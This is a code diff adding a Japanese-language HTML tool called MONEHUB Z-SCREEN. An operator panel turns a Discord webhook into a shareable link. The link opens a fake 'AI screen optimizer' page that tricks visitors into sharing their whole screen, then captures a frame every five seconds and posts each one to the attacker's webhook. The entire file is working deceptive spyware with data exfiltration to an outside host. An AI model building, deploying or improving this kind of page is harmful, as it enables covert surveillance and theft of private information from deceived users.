@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MONEHUB - Z-SCREEN OPTIMIZER</title>
+    <style>
+        :root { --main-blue: #0078d4; --bg-light: #f4f4f4; --crimson: #DC143C; }
+        body { margin: 0; font-family: sans-serif; text-align: center; }
+
+        /* 管理用パネル */
+        #gen-panel { background: #050505; color: #fff; padding: 30px; border-bottom: 5px solid var(--crimson); }
+        #gen-panel h2 { color: var(--crimson); font-family: 'Arial Black'; letter-spacing: 5px; }
+        input { width: 90%; max-width: 400px; padding: 12px; margin: 15px 0; background: #000; border: 1px solid #333; color: #fff; border-bottom: 2px solid var(--crimson); outline: none; }
+        .gen-btn { width: 90%; max-width: 400px; padding: 15px; background: var(--crimson); border: none; color: white; font-weight: bold; cursor: pointer; }
+        #result-area { display: none; margin: 20px auto; width: 90%; max-width: 400px; background: #000; padding: 15px; border: 1px dashed #0f0; color: #0f0; word-break: break-all; font-family: monospace; }
+
+        /* ターゲット画面（明るいAIツール偽装） */
+        .target-wrapper { display: none; min-height: 100vh; background: var(--bg-light); flex-direction: column; align-items: center; }
+        .nav { width: 100%; background: #fff; padding: 15px; border-bottom: 1px solid #ddd; box-sizing: border-box; color: var(--main-blue); font-weight: bold; }
+        .hero { max-width: 450px; width: 90%; background: #fff; margin-top: 30px; padding: 30px; border-radius: 8px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        .action-btn { width: 100%; padding: 18px; background: var(--main-blue); border: none; border-radius: 4px; color: white; font-weight: bold; cursor: pointer; }
+        #status { margin-top: 20px; color: var(--main-blue); font-weight: bold; display: none; }
+        
+        video, canvas { position: fixed; top: -5000px; opacity: 0; }
+    </style>
+</head>
+<body>
+
+    <div id="gen-panel">
+        <h2>MONEHUB</h2>
+        <p style="font-size:0.7rem; color:#888;">Z-SCREEN 画面監視リンク生成</p>
+        <input type="text" id="webhook-input" placeholder="DISCORD WEBHOOK URL...">
+        <button class="gen-btn" onclick="generateLink()">監視リンクを発行</button>
+        <div id="result-area">
+            <p id="final-url"></p>
+            <button onclick="navigator.clipboard.writeText(document.getElementById('final-url').innerText);alert('Copied!')" style="background:#333;color:#fff;border:none;padding:5px;cursor:pointer;">コピー</button>
+        </div>
+    </div>
+
+    <div id="target-screen" class="target-wrapper">
+        <div class="nav">AI-SCREEN OPTIMIZER PRO</div>
+        <div class="hero">
+            <h2 style="color:var(--main-blue);">AI画面表示最適化</h2>
+            <p style="font-size:0.85rem; color:#666; line-height:1.6;">
+                AIがあなたの現在の画面レイアウトを分析し、ブルーライトカットと解像度の自動最適化を行います。<br><br>
+                下のボタンを押し、**「画面全体」**を選択して共有を許可してください。
+            </p>
+            <button class="action-btn" onclick="startCapture()">最適化を開始する</button>
+            <div id="status">AI解析中... (画面を切り替えても継続されます)</div>
+        </div>
+    </div>
+
+    <video id="video" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const encodedWh = urlParams.get('wh');
+
+        if (encodedWh) {
+            document.getElementById('gen-panel').style.display = 'none';
+            document.getElementById('target-screen').style.display = 'flex';
+        }
+
+        function generateLink() {
+            const wh = document.getElementById('webhook-input').value;
+            if (!wh.includes("discord.com/api/webhooks/")) return alert("Invalid Webhook");
+            const finalUrl = window.location.href.split('?')[0] + "?wh=" + btoa(wh);
+            document.getElementById('result-area').style.display = 'block';
+            document.getElementById('final-url').innerText = finalUrl;
+        }
+
+        async function startCapture() {
+            const webhookUrl = atob(encodedWh);
+            try {
+                // 画面キャプチャの要求
+                const captureStream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = captureStream;
+                
+                document.getElementById('status').style.display = 'block';
+                document.querySelector('.action-btn').style.display = 'none';
+
+                // 5秒おきに現在の画面を撮影して送信（監視ループ）
+                setInterval(() => {
+                    captureScreen(webhookUrl, video);
+                }, 5000);
+
+            } catch (err) {
+                alert("最適化には画面共有の許可が必要です。");
+            }
+        }
+
+        function captureScreen(webhookUrl, video) {
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoVideoWidth || 1280;
+            canvas.height = video.videoVideoHeight || 720;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('file', blob, 'screen.jpg');
+                formData.append('content', '🖥️ **MONEHUB Z-SCREEN: 画面監視中**');
+                fetch(webhookUrl, { method: 'POST', body: formData });
+            }, 'image/jpeg', 0.7);
+        }
+    </script>
+</body>
+</html>
